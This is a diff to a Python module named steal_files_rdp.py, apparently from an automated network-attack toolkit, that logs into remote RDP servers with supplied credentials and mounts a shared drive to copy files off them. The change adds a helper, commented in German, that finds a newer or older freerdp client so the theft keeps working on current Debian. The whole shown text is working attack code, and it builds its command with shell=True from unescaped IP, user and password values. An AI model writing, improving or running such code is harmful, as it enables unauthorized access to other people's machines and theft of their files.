@@ -3,6 +3,7 @@ steal_files_rdp.py - This script connects to remote RDP servers using provided c
 """
 
 import os
+import shutil
 import subprocess
 import logging
 import time
@@ -13,6 +14,15 @@ from logger import Logger
 
 # Configure the logger
 logger = Logger(name="steal_files_rdp.py", level=logging.DEBUG)
+
+def find_rdp_client():
+    """RDP-Client finden. Debian 13 liefert freerdp3, aeltere freerdp2."""
+    for name in ("xfreerdp", "xfreerdp3", "xfreerdp2"):
+        path = shutil.which(name)
+        if path:
+            return path
+    return None
+
 
 # Define the necessary global variables
 b_class = "StealFilesRDP"
@@ -42,7 +52,11 @@ class StealFilesRDP:
             if self.shared_data.orchestrator_should_exit:
                 logger.info("RDP connection attempt interrupted due to orchestrator exit.")
                 return None
-            command = f"xfreerdp /v:{ip} /u:{username} /p:{password} /drive:shared,/mnt/shared"
+            client = find_rdp_client()
+            if client is None:
+                logger.error("Kein RDP-Client gefunden (xfreerdp/xfreerdp3): Aktion nicht verfuegbar")
+                return None
+            command = f"{client} /v:{ip} /u:{username} /p:{password} /drive:shared,/mnt/shared"
             process = subprocess.Popen(command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
             stdout, stderr = process.communicate()
             if process.returncode == 0:
